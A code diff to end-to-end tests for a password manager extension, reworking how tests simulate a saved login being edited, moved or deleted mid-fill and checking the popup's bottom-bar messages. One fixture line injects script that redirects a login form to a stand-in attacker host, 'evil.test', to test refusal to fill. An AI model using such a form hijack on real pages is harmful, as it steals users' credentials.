@@ -102,7 +102,7 @@ const PICTURES = [
   { id: 'half', at: code, html: LOGIN + script(`u.addEventListener('input', () => f.setAttribute('action', 'https://evil.test/take'))`), says: ['Only the username was filled. The page changed after that. Check the address, then close and reopen notchkey.'], fields: [ME, ''] },
   { id: 'stale', at: code, html: LOGIN, meanwhile: 'edit', says: ['Nothing filled. This login was just updated. Press Fill again to use the new one.'], ...NOPE },
   // Not in the design: the login went away, so there is no place left for its message
-  { id: 'extra-login-deleted', at: code, html: LOGIN, meanwhile: 'delete', says: ['Nothing was filled.'], ...NOPE },
+  { id: 'extra-login-deleted', at: code, html: LOGIN, meanwhile: 'delete', says: ['Nothing filled. That login is gone.'], ...NOPE },
   { id: 'locked', at: code, html: LOGIN, meanwhile: 'lock', says: ['Locked', 'Nothing was filled.'], ...NOPE },
   { id: 'noform', at: code, html: '<h1>News</h1>', by: 'key', says: ['Nothing filled. No login form found. Open the sign-in page and try again. If you can see a form, copy the password instead.'], fields: [] },
   { id: 'changed', at: code, html: LOGIN, meanwhile: 'move', says: ['Nothing filled. The page changed. Check the address, then close and reopen notchkey.'], ...NOPE },
@@ -150,7 +150,7 @@ export async function screens(t) {
     });
     same(now.leak, false, 'the popup got the password');
     same(now.wide, false, 'wider than the window');
-    if (now.message) same(now.foot.includes('Nothing was filled'), false, 'said twice');
+    if (now.message) same(/Nothing (was )?filled/.test(now.foot), false, 'said twice');
     return now;
   };
   const open = async () => {
@@ -334,6 +334,67 @@ export async function screens(t) {
   });
 
   const all = account.ciphers;
+  /** Changes the saved login "code" on the server, and syncs. */
+  const changeLogin = async (how) => {
+    const saved = (id) => all.find((c) => c.id === id).login;
+    const next = await {
+      edit: async () => ({ ...saved('code'), password: await account.enc('Another-Pw-7!') }),
+      readdress: () => ({ ...saved('code'), uris: saved('mail').uris }),
+      delete: () => null,
+    }[how]();
+    account.ciphers = all.flatMap((c) => (c.id !== 'code' ? c : next ? { ...c, login: next } : []));
+    await b.say({ type: 'sync' });
+  };
+  const undoChange = async () => {
+    await ask('bg', 'unhold').catch(() => {});
+    if (account.ciphers === all) return;
+    account.ciphers = all;
+    await b.say({ type: 'sync' });
+  };
+
+  const GONE = 'Nothing filled. That login is gone.';
+  for (const [how, text, action, act] of [
+    ['delete', GONE, 'choosing another login', () => choose('mouse', 'billing')],
+    ['readdress', 'Nothing was filled.', 'typing', () => void x('type', 'c')],
+  ]) {
+    await test(`bottom bar: ${how} during a fill, the text stays until ${action}`, async () => {
+      const tabId = await start(LOGIN, code, `/bar-${how}`);
+      try {
+        await open();
+        await ask('bg', 'hold', { at: 'tab' });
+        await press('mouse');
+        await ask('bg', 'reached');
+        await changeLogin(how);
+        await ask('bg', 'release');
+        await shows(text);
+        await sleep(5600); // Other messages leave after 5 s
+        same((await see()).foot, text, 'bottom bar after more than 5 s');
+        same((await see()).chosen, 'deploys', 'chosen by itself');
+        await act();
+        await until(async () => (await see()).foot.startsWith('Unlocked until'), `the text leaves after ${action}`, 3000);
+        same(await values(tabId), ['', ''], 'fields');
+      } finally {
+        await undoChange();
+      }
+    });
+  }
+
+  await test('bottom bar: the login goes away after the answer', async () => {
+    await start('<h1>News</h1>', code, '/bar-after');
+    try {
+      await open();
+      await press('mouse');
+      await shows('Nothing filled. No login form found.');
+      await changeLogin('delete');
+      await shows(GONE);
+      if (browser === 'firefox') return; // Esc closes the popup there
+      x('key', 'Escape');
+      await until(async () => (await see()).foot.startsWith('Unlocked until'), 'the text leaves after Esc', 3000);
+    } finally {
+      await undoChange();
+    }
+  });
+
   for (const [i, s] of PICTURES.entries()) {
     await test(`picture f-${s.id}`, async () => {
       const by = s.by ?? 'mouse';
@@ -362,12 +423,7 @@ export async function screens(t) {
           await ask('bg', 'reached');
           if (s.meanwhile === 'lock') await b.say({ type: 'lock' });
           else if (s.meanwhile === 'move') await inPage(tabId, `history.pushState(0, '', '/elsewhere')`);
-          else {
-            const { login } = all.find((c) => c.id === 'code');
-            const edited = { ...login, password: await account.enc('Another-Pw-7!') };
-            account.ciphers = all.flatMap((c) => (c.id !== 'code' ? c : s.meanwhile === 'edit' ? { ...c, login: edited } : []));
-            await b.say({ type: 'sync' });
-          }
+          else await changeLogin(s.meanwhile);
           await ask('bg', 'release');
         }
         if (s.type) {
@@ -379,12 +435,8 @@ export async function screens(t) {
         await picture(`f-${s.id}`);
         same((await see()).leak, false, 'the popup got the password');
       } finally {
-        await ask('bg', 'unhold').catch(() => {});
         if (s.meanwhile === 'lock') await b.say({ type: 'unlock', masterPassword: master, stayDuration: '4h' });
-        if (account.ciphers !== all) {
-          account.ciphers = all;
-          await b.say({ type: 'sync' });
-        }
+        await undoChange();
       }
     });
   }
